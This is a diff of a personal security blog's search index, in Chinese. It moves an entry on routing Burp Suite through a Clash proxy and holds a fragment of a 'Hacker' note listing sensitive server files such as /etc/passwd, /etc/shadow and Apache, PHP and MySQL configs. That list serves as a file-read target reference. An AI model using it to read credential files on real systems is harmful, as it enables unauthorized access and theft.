+&#x2F;etc&#x2F;passwd &#x2F;&#x2F; 账户信息&#x2F;etc&#x2F;shadow &#x2F;&#x2F; 账户密码文件&#x2F;usr&#x2F;local&#x2F;app&#x2F;apache2&#x2F;conf&#x2F;httpd.conf &#x2F;&#x2F; Apache2默认配置文件&#x2F;usr&#x2F;local&#x2F;app&#x2F;apache2&#x2F;conf&#x2F;extra&#x2F;httpd-vhost.conf &#x2F;&#x2F; 虚拟网站配置&#x2F;usr&#x2F;local&#x2F;app&#x2F;php5&#x2F;lib&#x2F;php.ini &#x2F;&#x2F; PHP相关配置&#x2F;etc&#x2F;httpd&#x2F;conf&#x2F;httpd.conf &#x2F;&#x2F; Apache配置文件&#x2F;etc&#x2F;my.conf &#x2F;&#x2F; mysql 配置文件
 ]]></content>
       <categories>
         <category>Hacker</category>
@@ -3192,6 +3192,19 @@ MapReduce对词频统计的过程
       </categories>
   </entry>
   <entry>
+    <title>BurpSuite+Clash</title>
+    <url>/2021/09/05/61577/</url>
+    <content><![CDATA[Burpsuite上层代理功能：
+Project Opitons选项下的Connections子选项，勾选Upstream Proxy Server这个板块
+“Add”添加代理，这里Destination host是要指定使用代理ip的主机，输入*代表对所有主机使用代理
+Proxy host是代理ip，这里我是以clash举例子，所以我写clash的本地IP，如果是其他的HTTP代理ip，就直接填写到这里，
+Proxy port就是端口，clash的本地端口是7890,所以我这里写7890，其他HTTP代理ip的端口是啥，就写啥，最后一个选项，选择无就好，点击OK
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
     <title>CTF常用在线工具</title>
     <url>/2021/01/30/64965/</url>
     <content><![CDATA[http://ctf.ssleye.com/
@@ -3239,19 +3252,6 @@ Baudot Code, Baudot-Murray Code (online tool) | Boxentriq
 ]]></content>
       <categories>
         <category>Notes</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>BurpSuite+Clash</title>
-    <url>/2021/09/05/61577/</url>
-    <content><![CDATA[Burpsuite上层代理功能：
-Project Opitons选项下的Connections子选项，勾选Upstream Proxy Server这个板块
-“Add”添加代理，这里Destination host是要指定使用代理ip的主机，输入*代表对所有主机使用代理
-Proxy host是代理ip，这里我是以clash举例子，所以我写clash的本地IP，如果是其他的HTTP代理ip，就直接填写到这里，
-Proxy port就是端口，clash的本地端口是7890,所以我这里写7890，其他HTTP代理ip的端口是啥，就写啥，最后一个选项，选择无就好，点击OK
-]]></content>
-      <categories>
-        <category>Hacker</category>
       </categories>
   </entry>
 </search>
